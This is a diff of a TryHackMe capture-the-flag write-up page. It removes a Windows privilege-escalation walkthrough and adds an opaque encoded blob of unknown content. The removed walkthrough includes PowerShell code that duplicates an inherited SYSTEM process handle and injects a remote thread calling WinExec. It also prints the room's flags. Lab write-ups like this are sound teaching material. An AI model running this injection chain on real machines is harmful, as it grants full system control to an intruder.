@@ -290,438 +290,398 @@ footer{border-top:1px solid var(--line)}
   <a class="mmenu-cta" href="https://tryhackme.com/room/sq4-hand-me-down-t18" target="_blank" rel="noopener">Launch TryHackMe Room</a>
 </div>
 
-<main id="main">
-  <!-- 01 HERO -->
-  <section id="top">
-    <span class="section-rule" aria-hidden="true"></span>
-    <div class="frame">
-      <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
-      <div class="eyebrow">
-        <div class="eyebrow-in">
-          <p class="hud muted"><span class="faint">01</span><span class="faint" aria-hidden="true"> / </span>Hand-Me-Down</p>
-          <p class="hud faint rhs">TryHackMe Sidequests 2026 · SQ4 Writeup</p>
-        </div>
-      </div>
-
-      <div class="hero-center">
-        <div class="hero-banner" aria-hidden="true">
-          <img src="https://cdn-images.tryhackme.com/room-icons/62ff64c3c859dc0042b2b9f6-1795714618181" alt="" loading="eager" decoding="async" referrerpolicy="no-referrer">
-        </div>
-        <div class="app-badge" data-reveal>
-          <img class="app-icon" src="https://cdn-images.tryhackme.com/room-icons/66704dd0e54a1f39bff7b1a1-1795776622729" alt="TryHackMe Sidequests 2026 SQ4 Room Logo" loading="eager" decoding="async" referrerpolicy="no-referrer">
-          <div class="app-name-row">
-            <span class="num-pill">SQ4</span>
-            <span class="app-wordmark">Hand-Me-<span>Down</span></span>
-            <span class="diff-badge diff-hard"><span class="diff-bars" aria-hidden="true"><i></i><i></i><i></i></span>Hard</span>
-          </div>
-        </div>
-
-        <h1 data-reveal>A SYSTEM handle, <span class="app-hl">handed down</span>.</h1>
-        <p class="hero-sub" data-reveal>
-          Sheriff Hashley has a jumpbox nobody can get into and a contractor nobody can reach — but the Device Health service does the hard part for you. It inherits its own SYSTEM process handle to a low-privilege tray, and that handle is all you need.
-        </p>
-
-        <div class="hero-actions" data-reveal>
-          <div class="btnrow">
-            <a class="btn btn-primary" href="#walkthrough">
-              <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M12 17V3"/><path d="m6 11 6 6 6-6"/><path d="M19 21H5"/></svg>
-              Read Walkthrough
-            </a>
-            <button class="btn btn-outline copy-flag" type="button" data-flag-index="0">
-              <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>
-              <span>Copy First Flag</span>
-            </button>
-            <a class="btn btn-outline" href="https://tryhackme.com/room/sq4-hand-me-down-t18" target="_blank" rel="noopener">
-              <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M7 7h10v10"/><path d="M7 17 17 7"/></svg>
-              TryHackMe Room
-            </a>
-          </div>
-          <p class="hud faint">Crash Dump Secrets &middot; Debug Switch &middot; Handle Inheritance &middot; Handle Duplication &middot; SYSTEM</p>
-          <div class="share">
-            <span class="hud share-label">Share</span>
-            <button class="btn btn-share" id="copyRoomBtn" type="button">
-              <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>
-              <span id="copyRoomLabel" aria-live="polite">Copy room link</span>
-            </button>
-            <a class="btn btn-share" href="https://tryhackme.com/room/sq4-hand-me-down-t18" target="_blank" rel="noopener">THM</a>
-          </div>
-        </div>
-      </div>
-
-      <figure class="showcase">
-        <div class="showcase-bar">
-          <figcaption class="hud faint">Timberline Device Health &middot; Attack Summary</figcaption>
-          <p class="hud faint">dump &rarr; handle &rarr; SYSTEM</p>
-        </div>
-        <div class="showcase-stage">
-          <span aria-hidden="true" class="tick tick-in-tl"></span>
-          <span aria-hidden="true" class="tick tick-in-tr"></span>
-          <span aria-hidden="true" class="tick tick-in-bl"></span>
-          <span aria-hidden="true" class="tick tick-in-br"></span>
-          <div class="pipeline-box">
-            <p class="hud app-hl">Five-Stage Compromise &middot; testuser &rarr; tray handle &rarr; LocalSystem</p>
-            <div class="pipeline-grid">
-              <div class="pcell">
-                <p class="hud faint">01 &middot; Leak</p>
-                <p class="v">svchost.dmp</p>
-                <p>A crashing config parser leaves the licence key in a readable crash dump.</p>
-              </div>
-              <div class="pcell">
-                <p class="hud faint">02 &middot; Trigger</p>
-                <p class="v">TDHADEBUG.log</p>
-                <p>A writable log directory flips the service into debug mode.</p>
-              </div>
-              <div class="pcell">
-                <p class="hud faint">03 &middot; Hand-off</p>
-                <p class="v">ExtStartSession</p>
-                <p>The SYSTEM service passes its own process handle to the tray.</p>
-              </div>
-              <div class="pcell">
-                <p class="hud faint">04 &middot; Dup</p>
-                <p class="v">DuplicateHandle</p>
-                <p>The tray's handle yields PROCESS_ALL_ACCESS to SYSTEM.</p>
-              </div>
-              <div class="pcell">
-                <p class="hud faint">05 &middot; SYSTEM</p>
-                <p class="v">WinExec</p>
-                <p>Remote thread runs cmd.exe as <code>nt authority\system</code>.</p>
-              </div>
-            </div>
-          </div>
-        </div>
-      </figure>
-    </div>
-  </section>
-
-  <!-- 02 HIGHLIGHTS -->
-  <section id="highlights">
-    <span class="section-rule" aria-hidden="true"></span>
-    <div class="frame">
-      <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
-      <div class="eyebrow">
-        <div class="eyebrow-in">
-          <p class="hud muted"><span class="faint">02</span><span class="faint" aria-hidden="true"> / </span>Concepts</p>
-          <p class="hud faint rhs">Windows Services, Handles &amp; Process Injection</p>
-        </div>
-      </div>
-
-      <div class="sec-head">
-        <h2 data-reveal>What's <span class="app-hl">inside</span>.</h2>
-      </div>
-
-      <ol class="grid-3">
-        <li class="gcard" data-reveal>
-          <div class="gcard-top"><span></span><p class="hud faint">01</p></div>
-          <h3>Crash Dumps Remember</h3>
-          <p>A full-memory dump captures strings, environment variables, and secrets that were never meant to leave the service — <code>strings64</code> is often enough.</p>
-        </li>
-        <li class="gcard" data-reveal>
-          <div class="gcard-top"><span></span><p class="hud faint">02</p></div>
-          <h3>Debug Flags as Attack Surface</h3>
-          <p>A behaviour switch that only checks whether a file exists in a user-writable directory is a privilege boundary you can move with <code>echo</code>.</p>
-        </li>
-        <li class="gcard" data-reveal>
-          <div class="gcard-top"><span></span><p class="hud faint">03</p></div>
-          <h3>Handles Are Capabilities</h3>
-          <p>Passing a process handle across a privilege boundary delegates every right baked into it. Inheritance is a design decision — and here it is the vulnerability.</p>
-        </li>
-        <li class="gcard" data-reveal>
-          <div class="gcard-top"><span></span><p class="hud faint">04</p></div>
-          <h3>Access Mask Misconception</h3>
-          <p><code>OpenProcess</code> may be blocked for a standard user, but <code>DuplicateHandle</code> on an inherited handle can grant <code>PROCESS_ALL_ACCESS</code> without ever touching the target directly.</p>
-        </li>
-        <li class="gcard" data-reveal>
-          <div class="gcard-top"><span></span><p class="hud faint">05</p></div>
-          <h3>Remote Thread Injection</h3>
-          <p><code>VirtualAllocEx</code> + <code>WriteProcessMemory</code> + <code>CreateRemoteThread</code> turns a duplicated process handle into code execution in another process.</p>
-        </li>
-        <li class="gcard" data-reveal>
-          <div class="gcard-top"><span></span><p class="hud faint">06</p></div>
-          <h3>Shared Service Design</h3>
-          <p>One <code>svchost.exe -k TimberlineGroup</code> hosts the service, while a per-session tray runs as the logged-on user — a natural place for a privileged hand-off.</p>
-        </li>
-      </ol>
-    </div>
-  </section>
-
-  <!-- 03 WALKTHROUGH -->
-  <section id="walkthrough">
-    <span class="section-rule" aria-hidden="true"></span>
-    <div class="frame">
-      <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
-      <div class="eyebrow">
-        <div class="eyebrow-in">
-          <p class="hud muted"><span class="faint">03</span><span class="faint" aria-hidden="true"> / </span>Walkthrough</p>
-          <p class="hud faint rhs">RDP &middot; Timberline Device Health</p>
-        </div>
-      </div>
-
-      <div class="sec-head">
-        <h2 data-reveal>Step-by-step <span class="app-hl">breach</span>.</h2>
-      </div>
-
-      <div class="walk-grid">
-        <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 01</span><span class="hud faint">Foothold</span></div>
-          <h3>Log In to the Jumpbox</h3>
-          <p>
-            RDP to the box as <strong>testuser</strong> with the supplied password. The account is only a member of <span class="inline-code">Remote Desktop Users</span> and holds <span class="inline-code">SeChangeNotifyPrivilege</span> plus <span class="inline-code">SeIncreaseWorkingSetPrivilege</span> — no admin rights, no <span class="inline-code">SeImpersonate</span>.
-          </p>
-        </article>
-        <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 02</span><span class="hud faint">Recon</span></div>
-          <h3>Find the Health Service</h3>
-          <p>
-            <span class="inline-code">TimberlineDHS</span> runs as <strong>LocalSystem</strong> through <span class="inline-code">svchost.exe -k TimberlineGroup</span>. Its core DLL sits under <span class="inline-code">C:\Program Files\Timberline Systems\Device Health\core</span>, with writable data in <span class="inline-code">ProgramData\...\logs</span>.
-          </p>
-        </article>
-        <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 03</span><span class="hud faint">User flag</span></div>
-          <h3>Mine the Crash Dump</h3>
-          <p>
-            The config parser blows its stack (<span class="inline-code">FAST_FAIL_STACK_COOKIE_CHECK_FAILURE</span>), leaving <span class="inline-code">crashdumps\svchost.exe.4392.dmp</span>. Unicode strings in the dump expose <strong>TDHA_LICENCE_KEY</strong> and the flag.
-          </p>
-        </article>
-        <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 04</span><span class="hud faint">Confirm</span></div>
-          <h3>Check the Agent Config</h3>
-          <p>
-            <span class="inline-code">LoadAgentConfig</span> parses <span class="inline-code">C:\ProgramData\...\config\agent.conf</span> and exports <span class="inline-code">TDHA_LICENCE_KEY</span>. The directory is locked to the user, but once you are SYSTEM the same <strong>LicenceKey</strong> value confirms the dump.
-          </p>
-        </article>
-        <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 05</span><span class="hud faint">Trigger</span></div>
-          <h3>Flip the Debug Switch</h3>
-          <p>
-            <span class="inline-code">IsDebugLoggingEnabled</span> only checks for <span class="inline-code">logs\TDHADEBUG.log</span>. The <span class="inline-code">logs</span> directory is writable by Users, so creating that file pushes the service into debug mode.
-          </p>
-        </article>
-        <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 06</span><span class="hud faint">Hand-off</span></div>
-          <h3>Restart the Tray, Inherit the Handle</h3>
-          <p>
-            In debug mode <span class="inline-code">ExtStartSession</span> loads <span class="inline-code">TimberlineHealthExt.dll</span> and launches the tray as the interactive user — handing over a handle to the service's own <strong>SYSTEM process</strong>. Kill the tray and the service relaunches it.
-          </p>
-        </article>
-        <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 07</span><span class="hud faint">Duplicate</span></div>
-          <h3>Clone the SYSTEM Handle</h3>
-          <p>
-            <span class="inline-code">handle64</span> shows the tray holding <span class="inline-code">Process svchost.exe(PID)</span>. From testuser, open the tray with <span class="inline-code">PROCESS_DUP_HANDLE</span> and duplicate that handle with <span class="inline-code">PROCESS_ALL_ACCESS</span> — no admin token required.
-          </p>
-        </article>
-        <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 08</span><span class="hud faint">Root</span></div>
-          <h3>Inject and Take the Flag</h3>
-          <p>
-            Allocate memory in the SYSTEM process, write your command, and start a remote thread at <span class="inline-code">WinExec</span>. <span class="inline-code">whoami</span> returns <strong>nt authority\system</strong>, and the Administrator's desktop yields the root flag.
-          </p>
-        </article>
-      </div>
-
-      <div class="codeblock">
-        <div class="codebar">
-          <span class="hud">Recon &middot; Service, Writable Paths, Crash Dumps</span>
-          <button class="copy-btn" type="button" data-copy-target="recon-code">Copy</button>
-        </div>
-        <pre id="recon-code"><span class="cmt"># the service runs as LocalSystem inside a shared svchost</span>
-<span class="prompt">C:\&gt;</span> sc qc TimberlineDHS
-SERVICE_NAME: TimberlineDHS
-        TYPE               : 20  WIN32_SHARE_PROCESS
-        START_TYPE         : 2   AUTO_START
-        BINARY_PATH_NAME   : C:\Windows\System32\svchost.exe -k TimberlineGroup
-        SERVICE_START_NAME : LocalSystem
-
-<span class="cmt"># ProgramData layout: logs is writable, config/core are not</span>
-<span class="prompt">C:\&gt;</span> icacls "C:\ProgramData\Timberline Systems\Device Health\logs"
-... BUILTIN\Users:(W) ...
-
-<span class="prompt">C:\&gt;</span> dir "C:\ProgramData\Timberline Systems\Device Health\crashdumps"
-svchost.exe.4392.dmp</pre>
-      </div>
-
-      <div class="codeblock">
-        <div class="codebar">
-          <span class="hud">User Flag out of the Crash Dump</span>
-          <button class="copy-btn" type="button" data-copy-target="dump-code">Copy</button>
-        </div>
-        <pre id="dump-code"><span class="cmt"># -u for UTF-16 strings; the licence key is stored as an environment value</span>
-<span class="prompt">C:\&gt;</span> strings64.exe -accepteula -u -n 6 ^
-      "C:\ProgramData\Timberline Systems\Device Health\crashdumps\svchost.exe.4392.dmp" ^
-      | findstr THM
-TDHA_LICENCE_KEY=THM{cr4sh_dump5_n3v3r_f0rg3t}
-
-<span class="cmt"># the same value is in agent.conf (readable once you are SYSTEM)</span>
-AssetTag=TBL-004821
-Site=Cypher Stream Utility District
-ManagedBy=Timberline Systems
-LicenceKey=THM{cr4sh_dump5_n3v3r_f0rg3t}</pre>
-      </div>
-
-      <div class="codeblock">
-        <div class="codebar">
-          <span class="hud">Debug Switch &rarr; Handed-Down Handle</span>
-          <button class="copy-btn" type="button" data-copy-target="debug-code">Copy</button>
-        </div>
-        <pre id="debug-code"><span class="cmt"># 1. flip debug logging on (Users can write here)</span>
-<span class="prompt">C:\&gt;</span> echo debug &gt; "C:\ProgramData\Timberline Systems\Device Health\logs\TDHADEBUG.log"
-
-<span class="cmt"># 2. force a fresh tray so ExtStartSession runs again</span>
-<span class="prompt">C:\&gt;</span> taskkill /IM TimberlineHealthTray.exe /F
-
-<span class="cmt"># 3. the new tray (still testuser) inherited the SYSTEM process handle</span>
-<span class="prompt">C:\&gt;</span> handle64.exe -accepteula -p &lt;trayPID&gt; -a | findstr /i "Process"
-  268: Process       svchost.exe(2344)</pre>
-      </div>
-
-      <div class="codeblock">
-        <div class="codebar">
-          <span class="hud">Duplicate the Handle &rarr; Remote Thread</span>
-          <button class="copy-btn" type="button" data-copy-target="inject-code">Copy</button>
-        </div>
-        <pre id="inject-code"><span class="cmt"># PowerShell + P/Invoke: duplicate handle 0x268 with full access</span>
-$tray = Get-Process TimberlineHealthTray
-$ht   = [K]::OpenProcess(0x40, $false, $tray.Id)          <span class="cmt"># PROCESS_DUP_HANDLE</span>
-[K]::DuplicateHandle($ht, [IntPtr]0x268, [K]::GetCurrentProcess(),
-                     [ref]$hSvc, 0x1FFFFF, $false, 2)     <span class="cmt"># PROCESS_ALL_ACCESS</span>
-
-<span class="cmt"># write a command string into svchost and run it via WinExec</span>
-$cmd  = 'C:\Windows\System32\cmd.exe /c whoami &gt; C:\Users\Public\sys1.txt'
-$mem  = [K]::VirtualAllocEx($hSvc, 0, $cmd.Length, 0x3000, 0x04)
-$w    = [IntPtr]::Zero
-[K]::WriteProcessMemory($hSvc, $mem, [Text.Encoding]::ASCII.GetBytes($cmd), $cmd.Length, [ref]$w)
-$winExec = [K]::GetProcAddress([K]::GetModuleHandle('kernel32.dll'), 'WinExec')
-[K]::CreateRemoteThread($hSvc, 0, 0, $winExec, $mem, 0, [ref]$tid)
-
-<span class="cmt"># the injected cmd runs as the service account</span>
-<span class="prompt">C:\&gt;</span> type C:\Users\Public\sys1.txt
-nt authority\system</pre>
-      </div>
-
-      <div class="codeblock">
-        <div class="codebar">
-          <span class="hud">Read the Root Flag</span>
-          <button class="copy-btn" type="button" data-copy-target="root-code">Copy</button>
-        </div>
-        <pre id="root-code"><span class="cmt"># same trick, different command: the Administrator's desktop</span>
-$cmd = 'C:\Windows\System32\cmd.exe /c type ^
-        C:\Users\Administrator\Desktop\flag.txt ^
-        &gt; C:\Users\Public\root.txt'
-
-<span class="prompt">C:\&gt;</span> dir C:\Users\Administrator\Desktop
-11/22/2026  09:20 PM                29 flag.txt
-
-<span class="prompt">C:\&gt;</span> type C:\Users\Public\root.txt
-THM{4_d00r_k3pt_0p3n_f0r_y}</pre>
-      </div>
-
-      <div id="chain" class="table-wrap">
-        <table>
-          <thead>
-            <tr>
-              <th>Stage</th>
-              <th>Weakness</th>
-              <th>Artifact</th>
-              <th>Result</th>
-            </tr>
-          </thead>
-          <tbody>
-            <tr>
-              <td><strong>1 &middot; Leak</strong></td>
-              <td>Crash dump keeps secrets in memory</td>
-              <td><code>crashdumps\svchost.exe.4392.dmp</code></td>
-              <td><span class="tag-cell ok">User flag</span></td>
-            </tr>
-            <tr>
-              <td><strong>2 &middot; Trigger</strong></td>
-              <td>Debug flag is a writable file</td>
-              <td><code>logs\TDHADEBUG.log</code></td>
-              <td><span class="tag-cell warn">Debug mode on</span></td>
-            </tr>
-            <tr>
-              <td><strong>3 &middot; Delegation</strong></td>
-              <td>Service hands its process handle to the tray</td>
-              <td><code>ExtStartSession</code> &rarr; <code>TimberlineHealthTray.exe</code></td>
-              <td><span class="tag-cell warn">SYSTEM handle in testuser process</span></td>
-            </tr>
-            <tr>
-              <td><strong>4 &middot; Escalation</strong></td>
-              <td><code>DuplicateHandle</code> bypasses <code>OpenProcess</code> limits</td>
-              <td><code>PROCESS_ALL_ACCESS</code> duplicate</td>
-              <td><span class="tag-cell ok">Full control of SYSTEM svchost</span></td>
-            </tr>
-            <tr>
-              <td><strong>5 &middot; SYSTEM</strong></td>
-              <td>Remote thread execution</td>
-              <td><code>VirtualAllocEx</code> + <code>CreateRemoteThread(WinExec)</code></td>
-              <td><span class="tag-cell ok">nt authority\system &rarr; root flag</span></td>
-            </tr>
-          </tbody>
-        </table>
-      </div>
-    </div>
-  </section>
-
-  <!-- 04 ANSWERS & FLAGS -->
-  <section id="answers">
-    <span class="section-rule" aria-hidden="true"></span>
-    <div class="frame">
-      <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
-      <div class="eyebrow">
-        <div class="eyebrow-in">
-          <p class="hud muted"><span class="faint">04</span><span class="faint" aria-hidden="true"> / </span>Flags</p>
-          <p class="hud faint rhs">Verified &middot; Both Flags Captured</p>
-        </div>
-      </div>
-
-      <div class="split-cta">
-        <div class="split-panel">
-          <p class="hud app-hl">Room Complete &middot; testuser &rarr; tray &rarr; SYSTEM</p>
-          <h3>Nobody could get in — <span class="app-hl">the service let you in.</span></h3>
-          <p>
-            Two flaws carry the whole box: a crashing parser that leaves its secrets in a readable dump, and a privileged service that hands its own SYSTEM process handle to a low-privilege tray. Duplicate the handle, inject a thread, and the Administrator's desktop is one command away.
-          </p>
-          <ul class="check-row hud">
-            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Dump Mined</li>
-            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Debug Flipped</li>
-            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Handle Duplicated</li>
-            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>SYSTEM Achieved</li>
-          </ul>
-        </div>
-        <div class="flag-box">
-          <p class="hud">Final Flag &middot; Root</p>
-          <code class="flag-val">THM{4_d00r_k3pt_0p3n_f0r_y}</code>
-          <button class="btn copy-flag" type="button" data-flag-index="1">
-            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>
-            <span>Copy Flag</span>
-          </button>
-        </div>
-      </div>
-
-      <div class="answers-grid">
-        <div class="acard">
-          <div>
-            <p class="hud faint">Flag 1</p>
-            <p class="acard-q">Something the service forgot to clean up.</p>
-          </div>
-          <div class="acard-a">
-            <span class="acard-val">THM{cr4sh_dump5_n3v3r_f0rg3t}</span>
-            <button class="copy-btn" type="button" data-copy-val="THM{cr4sh_dump5_n3v3r_f0rg3t}">Copy</button>
-          </div>
-        </div>
-        <div class="acard">
-          <div>
-            <p class="hud faint">Flag 2</p>
-            <p class="acard-q">The Administrator's desktop.</p>
-          </div>
-          <div class="acard-a">
-            <span class="acard-val">THM{4_d00r_k3pt_0p3n_f0r_y}</span>
-            <button class="copy-btn" type="button" data-copy-val="THM{4_d00r_k3pt_0p3n_f0r_y}">Copy</button>
-          </div>
-        </div>
-      </div>
-    </div>
-  </section>
+<main id="main" data-sq-title="A SYSTEM handle, handed down.">
+  <script type="application/octet-stream" id="sq-payload">
+6izG7ihdIfQPRQ02Jdj68O3acoD5sZkV/ZRUcqnrqtLFqXTlrHACKIfFUmcZDrGcACWdTIBCz1/l5Abm7gmUd7w7uzQ87p617bS5
+OBtLmlk+vxObJJ4KFWNTJsniSDF+NfxAsrLSVwXgNKyEAPLOebZkJPcuib6uT0D68FNbU9IVilHYN5fFBlGmmrHaeoBt8k3kj+Ve
+DYVp3SkuehHqxGtLYaQCO+s5nutLa1xxxRXD6/ptyeAcqSDDPAlblAtEOVGKFtdRhposr5gSXOCkShURXhjXz2AtzgApN1DmyYHO
+M/NZ8o+c+9jyjiWi33PrNG7lX0raHoGvRpihzlT3kwFRDqZIML/AHAV4ZfxERfGRjQrNARNVZZlL4NBcheqJ2evC7wK4YoJgACYp
+ydiQ6WsHEJB4tONRrg9BcfP+NhUrmD+NgXkwGJfZ3uhA+W/H2urUxvzuvAtfLfPlhAKaPP1xxudbO7AkyOdL0QsFBH13qBPSqoIv
+nxunjynPt4iIiB+s2zv/vjjTK8bZHRIGGCXvV5Bn21qmMfHHlxoUKchzF6UWkNwXF3EORwlCn+q2G5ODlHpOCv8pK+RnhrB86QRq
+upVguBeBs1C4aFPR9Ee/1Qzel3yUH0xQ/dbxpVp7E9K/T9FGaWcBgeAR+vKRzMVxTRiDywxyxews3Rg6y2B+Xy6v0K3WWhfMB6mA
+G/v9rioiGTg6027i0jCbOiGC1NkwkydlpNgzHEaIgZyOF7V7SDjLXWS++Z7lToxwkiywfBwj4GdKqimlEpn0BtH5K+PZWKyIbB9P
+BI7ue/AzH2x1HsrAxY+IYFfHv+0LktthFJJCpa59Wz3WM7tdxjoi9ugou2O1eGLLZOjcC2f4ybPGn/kKmnogr0UWYwpqHLVTFjZK
+pdG0r87HUQCPwfYtcJuzJQsRruW+zPXk1C2rIKk7g0+K1Yw+mWw+REmJIRgakJnA+Qk5qlmm3W565xklAIs0wJ9Kx0AO8AvkR+/C
+ITYDtFAMlikD1g2z+Ua3KFeccvi5QeL4FbmSUhQQ3P/ylcuhu+IlztZVC+AdXOrxqvuh4HiMYKvqvJaRsjOL7oyH0gy3JKJhcznO
+ZbiQPfoyNZDLaij3cmF4Jtb6Ees+K3b9jcE+fyBFW+p+6AbQP9ejE21QsGgEshhTw4fe35zlR41TYr8ZFRRQnGMXdFR8u4NmqkX4
+yLk/MKvs3eOszEMXcPFLspCELR7F9ZQorkRilDOrNG5PasGlN8gCZ9RDSwMJLj9jIqKR1u3exm/tC1WC/Ncjl34v8PkJRleqaXxv
+4oupYYan2TA6DbR46E96FJsaEMGYvlfRevf+hCy5fB0HzgHv8axwvOGPQY+b3JxOljJhmrNTU3LwloYbi05AAobkBwOHgntsYiUP
+bUg4HJ/PCT3J1//CZUYUso4s351zRbAHfPpMg5uKUnnEE32Y5kf0jdjSGPuZfzekSlExh9jXaBViEkbVdZrFvKB9dQcx4DgxZVGk
+DfymHNnUNXCtJw8HbCLg9mE1b79/SKM1G4JGiWXDs8vk87UDzem1k1JV4qwZ2Hd8j6Y/T8Ck0SHROKmQkUUyJEZZfLNiFGLyRqXD
+1xBAyslH1R+K7jdhwxkT6ZJm+xJ22tpmv9KYJoccZPniXp5Erowa9oCnwkulBFQEZYYV07If5cr6S2picJG1cc/S2B0OP0ksLdiM
+xEEIDlx6HG5tEsvvPCAHQqwTfkwq/PnHhrEshXijGUKBR+BYi+mrcAZus9C1c/WbXX2sKQqdcbz1Zohcgj+pYju7FTVwdZPxU03s
+A96L5UfAmPRvZDb/7h7uQCVliJU55WY7EKmMpH71gVbHZUzgzWUeEGfraZfMEUDU339bhbhn0ZIEtb1OT1dK0ct/k3b/PET2tOp1
+grbdPpvcZYXeDN+D2/UUa1pH3qiTkDC9vf1nHStgTI4+GpKWa80TP15IkZz1U96a/65xHlWCd/8P5Ut/x6Xv/B7UAdGHMThxKI1d
+fBBUurmd4dY+RoBeXYlpSCdGDfg7yN6bqgoFwDeGCj7jy8L/Idgj4beXOyJwoYl3+YlGrMHOA+uhyYIxqFZZBntujWZ81jsvDSti
+xPzyIMAW3LYCnmx43LrKwBWH6JYJ5RWURQXvjRZu6zNu2QIHnpgbO+AhYRnJlvobTc8wFJVRXXZnXk0TiF6X57gqyUjc8r+Rena3
+rtxUKMTfumku1va/39fnFzVBfOmEWyCLnFmTFw/NIe+agv836QEv6+66i/6FBY0ZIJBTQ00LDBqjXOhHeOB8VXQD3ZBtDL+IpE5+
+m82UOeA452aHSW6pJ6K4jMVsxNxP+wzGVSCbVPwRU/LOEr5PhlOOSvB+xAePezhnHtxIVqNTM5tBgHQh63PmODSdhEIpqBOLE1tP
+D9NI4VKFd+2mRxy6oXU/trRDvn79Yg14l6kviSmaql0LUPJ7SM2JHLBcu3eGSQs0JV5EziJvp1SIOgHlExld3T0hF/Fq8/Af0B1u
+0xSzGyIysdfA2x/UQA6TeLX2wmfr7dwpXcf0/CF88I5ogBoDU/51quTwbrh+QXGeMEZBi+ak8Endhto1HiaScJbA4ZU2YsmKnIlk
+N6+W3rMhtoXtvrvNNqzs8pAwB+xuZl/O60my8SkWbeeJB7F3r5iVi9JjH1LhWNZeAtR7X+uOWmQMbq/5rhcFhqW4ZcNOftD8PXq1
+dgn5vnkErDgeRu7YZbYtuG29VJLN9HOZ2f3vgi58bTdpmkrRsQRH0mAB8gATCTJrPCR573ggB110LujxYb75tYOinoOfz6qnJSdT
+ZF3uC5uM21apaoZSYmQ0p+Ryyo1iOF/Rlu/JKpaphFLX4lE5kKyyHwFZR8MWQ3UMPQTCHBT/Jn6JmFNv412eszeapsXjyCy7Bukg
+NvFENq5HopRS/p2okBwA3y2VqnMvCuCpDAJyA4rRbPb8aVpuXEr/8TmQT7reK9AG+gJ+t/ByeBekZWNmGN+nMiJfjZXrjdEIqlve
+8dtZmcuZzTQPuP+CWitvHqoq+4Sfd9cbKR9zjj3FhWnbeUJT5SbvuCeXTlHRvLzOmgeVvlZa3TCaZemQJPZd7qUaTrwS2NgYhG2g
+cncJDwZGqAaK/loGTbymdMvm/Jh3uYBgA1yIZM7+D51lMbAk822wv9YJ1sT9srAIw1Blb+f+9CBoJ1wLi4wV431lIcOarH1ZpbEZ
+0Nr0ztlyPYSSeNw7F89yIeNn+qYOI3SXNmv8BbWOIOcC5qe6P0DfJcSBowiOliI205+sLOAqNu9+8MCvNcsjSXuNGdNCnS3dLOD3
+Bw8+LE/gTODxAVAvlaOVMVr287idv0AuDpbybmjdqFzSqEAVXPgDSqMG7lAiD/83WbqSJ+Ax92l5pEgck7KfJOfoAp/w1FdKkcLl
+ak8wlkakqmUphK1Rp+ov/9ZG+nhCpiufPfqkJQFXt9DklwD+HumsqKc9T06idURmGQq4qQvBNOqVey596pPBbuSp6AEsBkDwYO+P
+/9DK7GJuyPzafCFJdIBilo2BoyUuICzUyBqu506BvqqUSrGiYJW1b3lH7qqJVb5djTrYQRVX9hgOUmZltmPv6FBk6k+OCDh4vI5+
+15PdEx2L8Oe7EGtfEp/UvDLe4T0BvVymrzY6UIzlPAnezPhfUWk6fgbs1mlPt+xtozsrRfOF9adMHbV85PqqpGqliz/PbGkZJB2L
+5KeduDVw9hdLlkzNnDlb8xEo8yD+fncDdtnkg4ZQxEw80Zgex3dA1UtkSEyd0oJb+kyT24KlYlW5eq1sasfzhaDkW89JxmJJq2Qc
+SZ+M2ZJzN5Pj4apjjSxeTJ8mSdpzW3stFi7nQTT/H7nHz1uebUULIVyoxcfYi2WtjGOsUQEhYZjJYWTx6m0WdOpw72yimjjFjay3
+YTzDteAnzVhdfRZgXbSAku23gV3+YJl8PEo42LdctaPSWljywjgrh2VZJW2sbRYsZVCkNg6AK2bvrx4zJifZQXUSTWt0kuNUdwWI
+HJj73jRk6p7TOgvMTZX7EMjyseHlfTcAlvMjzdevv00KzdJg317HaKZrdIfS1oDDSE89V2wO7bYhlZkw0JY6jej2B94MCsfRh+jC
+SqFyF0IWJDb65/FoPhmmAjG0YhhW2GgWnVVI3oH7BrUOqNIz/pKWEfmryfz+s+b+y/G1aH4wvACjWplVFx4oL8LiO71aL0W9Ptxy
